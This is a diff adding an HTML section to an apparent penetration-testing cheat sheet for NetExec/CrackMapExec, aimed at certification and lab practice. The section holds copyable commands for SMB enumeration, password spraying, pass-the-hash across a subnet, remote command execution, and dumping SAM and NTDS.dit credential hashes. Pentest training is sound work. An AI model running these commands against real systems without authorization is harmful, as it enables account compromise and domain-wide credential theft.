@@ -1,0 +1,68 @@
+<section class="tool-section" id="crackmapexec" data-category="Active Directory">
+  <div class="section-header">
+    <div class="section-icon">🗡️</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Active Directory</div>
+      <h1 class="section-title">NetExec / CrackMapExec</h1>
+      <div class="section-desc">Swiss army knife for network and Active Directory pentesting. Enumerate, spray credentials, execute commands, and dump secrets across SMB, WinRM, LDAP, SSH, and more.</div>
+      <div class="section-badges"><span class="badge badge-cpts">CPTS</span><span class="badge badge-htb">HTB</span><span class="badge badge-pnpt">PNPT</span></div>
+    </div>
+  </div>
+  <div class="alert alert-info"><span class="alert-icon">ℹ️</span><span>NetExec (nxc) is the actively maintained fork of CrackMapExec (cme). Commands are interchangeable — substitute <code>nxc</code> for <code>cme</code> in all commands.</span></div>
+  <div class="subsection">
+    <div class="subsection-title">SMB Enumeration</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.0/24" data-desc="Enumerate SMB on entire subnet">
+        <div class="cmd-card-header"><span class="cmd-label">Subnet SMB Sweep</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nxc smb 10.10.10.0/24')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.0/24</div><div class="cmd-desc">Discovers Windows hosts, shows hostname, domain, OS version, SMB signing. Essential for internal network enumeration.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.10 -u user -p password --shares" data-desc="List shares with credentials">
+        <div class="cmd-card-header"><span class="cmd-label">List Shares</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nxc smb 10.10.10.10 -u user -p password --shares')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.10 -u user -p password --shares</div><div class="cmd-desc">List accessible shares with READ/WRITE permissions. Look for non-default shares that might contain sensitive data.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.10 -u user -p password --users" data-desc="Enumerate domain users">
+        <div class="cmd-card-header"><span class="cmd-label">Enumerate Users</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nxc smb 10.10.10.10 -u user -p password --users')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.10 -u user -p password --users</div><div class="cmd-desc">Dumps all domain users via RPC. Fast alternative to ldapsearch for user enumeration.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.10 -u user -p password --pass-pol" data-desc="Get password policy">
+        <div class="cmd-card-header"><span class="cmd-label">Password Policy</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nxc smb 10.10.10.10 -u user -p password --pass-pol')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.10 -u user -p password --pass-pol</div><div class="cmd-desc">Retrieve password policy before spraying! Know the lockout threshold (typically 5 bad attempts) to avoid locking accounts.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection">
+    <div class="subsection-title">Credential Testing & Spraying</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.10 -u users.txt -p 'REDACTED_TEST_PASSWORD' --continue-on-success" data-desc="Password spray against user list">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Password Spray</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"nxc smb 10.10.10.10 -u users.txt -p 'REDACTED_TEST_PASSWORD' --continue-on-success\")">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.10 \
+  -u users.txt -p 'REDACTED_TEST_PASSWORD' \
+  --continue-on-success</div><div class="cmd-desc">One password against many users. ALWAYS check password policy first. <code>[+]</code> = valid, <code>Pwn3d!</code> = admin. Wait 30+ min between sprays.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.0/24 -u administrator -H 'aad3b435b51404eeaad3b435b51404ee:ntlmhash' --local-auth" data-desc="Pass-the-hash across network">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Pass-The-Hash (Network)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"nxc smb 10.10.10.0/24 -u administrator -H 'aad3b435b51404eeaad3b435b51404ee:NTHASH' --local-auth\")">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.0/24 \
+  -u administrator \
+  -H 'aad3b435b51404eeaad3b435b51404ee:NTHASH' \
+  --local-auth</div><div class="cmd-desc">Test local admin NTLM hash across entire subnet. <code>--local-auth</code> for local accounts. Identifies password re-use — lateral movement gold.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection">
+    <div class="subsection-title">Remote Execution & Secrets</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.10 -u user -p password -x 'whoami /all'" data-desc="Execute command via SMB">
+        <div class="cmd-card-header"><span class="cmd-label">Command Execution</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"nxc smb 10.10.10.10 -u user -p password -x 'whoami /all'\")">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.10 -u user -p password -x 'whoami /all'</div><div class="cmd-desc">Execute command via SMBExec. Requires admin privileges. Use <code>-X</code> for PowerShell. Great for command execution without full shell.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.10 -u user -p password --sam" data-desc="Dump SAM database">
+        <div class="cmd-card-header"><span class="cmd-label">Dump SAM Hashes</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nxc smb 10.10.10.10 -u user -p password --sam')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.10 -u user -p password --sam</div><div class="cmd-desc">Dump local SAM database — local account NTLM hashes. Requires local admin. Test hashes with PTH for lateral movement.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.10 -u user -p password --ntds" data-desc="Dump NTDS.dit (Domain Controller)">
+        <div class="cmd-card-header"><span class="cmd-label">Dump NTDS (Domain Admin)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nxc smb 10.10.10.10 -u user -p password --ntds')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.10 -u user -p password --ntds</div><div class="cmd-desc">Dump NTDS.dit from DC — ALL domain password hashes. Requires Domain Admin. Use after DCSync or DC compromise.</div></div>
+      </div>
+    </div>
+  </div>
+</section>
